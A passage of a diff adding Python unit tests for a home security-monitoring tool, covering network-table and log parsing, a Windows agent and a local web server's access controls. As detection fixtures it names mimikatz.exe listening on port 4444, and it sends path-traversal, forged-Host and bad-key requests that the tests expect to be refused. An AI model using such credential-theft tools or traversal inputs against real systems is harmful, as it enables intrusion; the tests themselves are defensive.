+                  "tcp6": head + row.format(ip("::ffff:10.0.0.1") + ":0016", ip("::ffff:10.0.0.2") + ":1388", "01", 0, 13),
+                  "udp": head + row.format(ip("0.0.0.0") + ":0035", ip("0.0.0.0") + ":0000", "07", 1000, 14)}
+        conns, listens = LinuxCollector.parse_proc_net(tables, {"12": 77})
+        self.assertEqual(listens, [("tcp", "0.0.0.0", 22, -1), ("udp", "0.0.0.0", 53, -1001)])
+        self.assertEqual(conns, [("tcp", "192.168.1.5", 50000, "8.8.8.8", 443, "ESTABLISHED", 77), ("tcp", "192.168.1.5", 50001, "8.8.8.8", 443, "TIME_WAIT", 0),
+                                 ("tcp", "10.0.0.1", 22, "10.0.0.2", 5000, "ESTABLISHED", -1)])
+
+    def test_macos(self):
+        text = "p501\nf10\nPTCP\nn192.168.1.5:5000->8.8.8.8:443\nTST=ESTABLISHED\nf11\nPTCP\nn*:8080\nTST=LISTEN\np77\nf3\nPUDP\nn*:*\nf4\nPTCP\nn[::1]:631\nTST=LISTEN\n"
+        conns, listens = LsofCollector.parse_lsof(text)
+        self.assertEqual(conns, [("tcp", "192.168.1.5", 5000, "8.8.8.8", 443, "ESTABLISHED", 501)])
+        self.assertEqual(listens, [("tcp", "0.0.0.0", 8080, 501), ("tcp", "::1", 631, 77)])
+        procs = LsofCollector.parse_ps("  501   1  502 Tue Dec 23 10:00:00 2026 /Applications/My App.app/x --flag\n 9 1 0 Tue Dec 23 10:00:00 2026 /sbin/launchd\n",
+                                      "  501 /Applications/My App.app/x\n    9 /sbin/launchd\n", 502)
+        self.assertEqual((list(procs), procs[501]["name"], procs[501]["cmd"]), ([501], "x", "/Applications/My App.app/x --flag"))
+
+    def test_agente_windows(self):
+        t = self.tracker()
+        c = WindowsCollector(t, {"proxy_port": 8890, "interval": 2}, self.store, lambda *a: None)
+        c.handle({"t": "hello", "pid": 50, "profile": "", "appdata": "", "programdata": "", "documents": ""})
+        base = {"t": "proc", "ppid": 1, "mine": True, "parent": "explorer.exe (1)", "parent_path": r"C:\Windows\explorer.exe", "parent_cmd": "", "signer": "Acme", "boot": False}
+        c.handle({**base, "pid": 60, "name": "mimikatz.exe", "path": r"C:\x\mimikatz.exe", "cmd": "mimikatz"})
+        c.handle({"t": "snap", "tcp": ["0.0.0.0|4444|0.0.0.0|0|2|60", "127.0.0.1|5555|127.0.0.1|8890|5|60"], "udp": ["0.0.0.0|53|60"], "pids": [60]})
+        self.assertEqual({k: v["name"] for k, v in c.proxy_clients.items()}, {5555: "mimikatz.exe"})
+        log = {"t": "log", "channel": "Microsoft-Windows-Windows Defender/Operational", "id": 5001, "rec": 10, "pid": 1, "provider": "x", "ts": time.time(), "fields": {}}
+        c.handle(log)
+        c.handle(log)  # reenvío tras reiniciar: no se cuenta de nuevo
+        self.assertEqual({k: a["count"] for k, a in self.alerts().items()}, {"PROC-043": 1, "RED-041": 1, "AV-003": 1})
+
+    def test_red(self):
+        self.assertEqual([scope_of(i, {"192.168.1.5"}) for i in ("::1", "192.168.1.5", "192.168.1.9", "8.8.8.8", "fe80::1")],
+                         ["loopback", "propio", "lan", "publica", "lan"])
+        self.assertEqual(clean_ip("[::ffff:1.2.3.4]"), "1.2.3.4")
+
+    def test_auth_log_y_tail(self):
+        self.assertEqual(AUTH_LINE.match("Dec 23 10:36:40 host sshd[12]: Failed password for a from 1.2.3.4 port 1").groups(), ("sshd", "Failed password for a from 1.2.3.4 port 1"))
+        self.assertEqual(AUTH_LINE.match("2026-12-23T10:36:40.1+00:00 host sudo: a : x").group(1), "sudo")
+        self.assertIsNone(log_event("kernel", "x"))
+        ev = log_event("sshd", "Accepted publickey for ana from 1.2.3.4 port 1 ssh2")
+        self.assertEqual((ev["User"], ev["SourceIp"]), ("ana", "1.2.3.4"))
+        f = Path(self.tmp.name, "l")
+        f.write_bytes(b"viejo\n")
+        t = Tail(str(f))
+        self.assertEqual(t.lines(), [])
+        with f.open("ab") as h:
+            h.write(b"uno\ndo")
+        self.assertEqual(t.lines(), ["uno"])
+        with f.open("ab") as h:
+            h.write(b"s\n")
+        self.assertEqual(t.lines(), ["dos"])
+
+
+@contextlib.contextmanager
+def temp_dir():
+    d = tempfile.mkdtemp()
+    try:
+        yield d
+    finally:
+        shutil.rmtree(d, ignore_errors=True)
+
+
+class ServerTest(unittest.TestCase):
+    def test_arranca_responde_y_se_protege(self):
+        socks = [socket.socket() for _ in range(3)]
+        for s in socks:
+            s.bind(("127.0.0.1", 0))
+        port, road, lan = (s.getsockname()[1] for s in socks)
+        for s in socks:
+            s.close()
+        with temp_dir() as d:
+            Path(d, "config.json").write_text(json.dumps({"web_port": port, "road_port": road, "lan_port": lan, "reverse_dns": False}), "utf-8")
+            p = subprocess.Popen([sys.executable, "-m", "soc_l1", "--sin-proxy", "--red", "127.0.0.1"], cwd=ROOT, env={**os.environ, "SOC_DATA": d}, stdout=subprocess.DEVNULL)
+
+            tls = ssl.create_default_context()
+            cookies = []
+            tls.check_hostname, tls.verify_mode = False, ssl.CERT_NONE
+
+            def call(path, body=None, base=f"http://127.0.0.1:{port}", **headers):
+                req = urllib.request.Request(base + path, None if body is None else json.dumps(body).encode(),
+                                             {k.replace("_", "-"): v for k, v in headers.items()})
+                try:
+                    with urllib.request.urlopen(req, timeout=10, context=tls) as r:
+                        cookies.append(r.headers.get("Set-Cookie"))
+                        return r.status, r.read()
+                except urllib.error.HTTPError as e:
+                    with e:
+                        return e.code, e.read()
+            try:
+                for _ in range(100):
+                    try:
+                        call("/")
+                        break
+                    except OSError:
+                        time.sleep(0.3)
+                time.sleep(5)
+                state = json.loads(call("/api/state")[1])
+                self.assertTrue(state["status"]["sources"])
+                self.assertGreaterEqual(len(json.loads(call("/api/rules")[1])["rules"]), 130)
+                self.assertEqual([call(p)[0] for p in ("/", "/app.js", "/panel.js", "/charts.js", "/style.css", "/proxy.pac", "/api/stats?range=1h", "/api/stats?range=x", "/../soc.db")],
+                                 [200] * 7 + [400, 404])
+                rule = {"key": "RED-020", "enabled": False}
+                self.assertEqual([call("/api/state", Host="malo.example")[0], call("/api/rule", rule)[0], call("/api/ingest", {})[0],
+                                  call("/api/rule", rule, X_SOC="1")[0]], [403, 403, 403, 200])
+                policy = {"lists": [{"kind": "puerto", "value": "8080", "action": "permitir"}], "levels": {"RED-020": 15}}
+                self.assertEqual([call("/api/policy", policy)[0], call("/api/policy", {"levels": {"X": 99}}, X_SOC="1")[0], call("/api/policy", policy, X_SOC="1")[0],
+                                  call("/api/policy/add", {"kind": "ip", "value": "10.0.0.9", "action": "avisar"}, X_SOC="1")[0]], [403, 400, 200, 200])
+                view = json.loads(call("/api/policy")[1])
+                self.assertEqual((len(view["policy"]["lists"]), next(r["level"] for r in view["rules"] if r["key"] == "RED-020")), (2, 15))
+                self.assertEqual([call(p)[0] for p in ("/config", "/config.js", "/config.css", "/forensics.js", "/api/forensics?kind=flows&id=999999", "/api/forensics?kind=settings&id=1")], [200] * 4 + [404, 400])
+                self.assertIn(b"road.js", call("/", base=f"http://127.0.0.1:{road}")[1])
+                self.assertEqual([call("/api/state", base=f"http://127.0.0.1:{road}")[0], call("/api/state", base=f"http://127.0.0.1:{road}", Host="malo.example")[0]], [200, 403])
+                # Desde otros dispositivos: nada sin la clave
+                far = f"https://127.0.0.1:{lan}"
+                self.assertIn(b"login.js", call("/", base=far)[1])
+                self.assertEqual([call("/api/state", base=far)[0], call("/api/policy", base=far)[0], call("/api/rule", rule, far, X_SOC="1")[0], call("/api/ingest", {}, far)[0],
+                                  call("/login", {"key": "mala"}, far, X_SOC="1")[0], call("/api/state", base=far, Cookie="soc=")[0]], [401] * 6)
+                key = Path(d, "access.key").read_text().strip()
+                self.assertEqual([call("/login", {"key": key}, far)[0], call("/login", {"key": key.upper()}, far, X_SOC="1")[0]], [403, 200])
+                self.assertTrue(all(x in cookies[-1] for x in ("HttpOnly", "Secure", "SameSite=Strict")))
+                session = {"Cookie": cookies[-1].split(";")[0]}
+                self.assertEqual([call("/api/state", base=far, **session)[0], call("/api/rule", rule, far, **session)[0], call("/api/ingest", {}, far, **session)[0],
+                                  call("/logout", {}, far, X_SOC="1", **session)[0], call("/api/state", base=far, **session)[0]], [200, 403, 403, 200, 401])
+                self.assertEqual(call("/api/state", **session)[0], 200)
+            finally:
+                p.send_signal(signal.SIGTERM)
+                code = p.wait(30)
+            if os.name != "nt":
+                self.assertEqual(code, 0)
+
+
+if __name__ == "__main__":
+    unittest.main()
